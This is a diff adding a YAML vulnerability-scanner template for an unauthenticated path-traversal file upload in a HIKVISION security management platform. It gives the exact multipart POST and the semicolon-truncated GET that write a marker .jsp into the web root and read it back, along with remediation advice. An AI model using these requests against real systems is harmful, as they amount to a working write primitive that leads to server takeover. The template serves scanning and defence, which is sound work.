@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0484
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /svm/api/external/report
+    Headers: 'Content-Type: multipart/form-data; boundary=TssPocBoundary'
+    PostData: "--TssPocBoundary\r\nContent-Disposition: form-data; name=\"file\"; filename=\"../../../../../../../../../../../opt/hikvision/web/components/tomcat85linux64.1/webapps/eportal/$f.jsp\"\r\nContent-Type: application/zip\r\n\r\nTSSHIKVISION12345\r\n--TssPocBoundary--\r\n"
+    AdditionalParams: $f=randAlphaNum(10)
+    Remark: 以路径穿越文件名上传纯文本标记 JSP 到 eportal 目录（内容为纯文本，不含代码）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /portal/ui/login/..;/..;/$f.jsp
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 通过分号截断路径访问上传的标记文件，验证写入是否成立
+    ExecuteCondition: isNotEmpty($f)
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSHIKVISION12345
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: HIKVISION
+Lang:
+  - java
+Tech:
+  - hikvision
+Tags:
+  - upload
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: HIKVISION 综合安防管理平台 svm/api/external/report 任意文件上传
+    Description: |-
+      海康威视综合安防管理平台 /svm/api/external/report 报告上传接口存在任意文件上传：
+      文件名可携带 ../../ 路径穿越，把文件写入 /opt/hikvision/web/components/tomcat85linux64.1/webapps/eportal/
+      等 Web 目录（配合 /portal/ui/login/..;/..;/ 分号截断即可访问），进一步可获取服务器权限。
+      （**写入验证**）：上传文件名为 eportal/$f.jsp 的**纯文本标记**（内容不含任何 JSP 代码），
+      再经分号截断路径 GET /portal/ui/login/..;/..;/$f.jsp 取回标记串即判定。
+      已知边界：仅适用于按语料路径部署（tomcat85linux64.1/eportal）的版本，其余部署路径第二步 404 判不命中；
+      写入的 $f.jsp 为纯文本（无代码），命中后请人工删除。
+    Solution: 升级到官方修复版本；/svm/api/external/report 强制认证并校验文件名；清理 eportal 目录下可疑 JSP/标记文件（含本模版写入的 $f.jsp）。
+    AffectedProducts: HIKVISION 综合安防管理平台（iSecure Center / HikCentral）
+  en:
+    Name: HIKVISION svm/api/external/report Arbitrary File Upload
+    Description: |-
+      The /svm/api/external/report upload endpoint of the HIKVISION integrated security management
+      platform allows arbitrary file upload: the filename carries ../ path traversal writing files into
+      /opt/hikvision/web/components/tomcat85linux64.1/webapps/eportal/ and other web directories (reachable via
+      the /portal/ui/login/..;/..;/ semicolon-truncated path), leading to server takeover.
+      Judgment basis (**write verification**): upload a **plain-text marker** named eportal/$f.jsp (no JSP code
+      in the content), then GET /portal/ui/login/..;/..;/$f.jsp via the semicolon-truncated path and retrieve
+      the marker.
+      Known limitations: only applies to deployments matching the corpus paths (tomcat85linux64.1/eportal);
+      other layouts 404 on step 2 → no match; the written $f.jsp is plain text (no code) — delete it after a hit.
+    Solution: Upgrade to the official fixed version; enforce authentication on /svm/api/external/report and validate filenames; clean suspicious JSP/marker files under eportal (including the $f.jsp written by this template).
+    AffectedProducts: HIKVISION Integrated Security Management Platform (iSecure Center / HikCentral)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
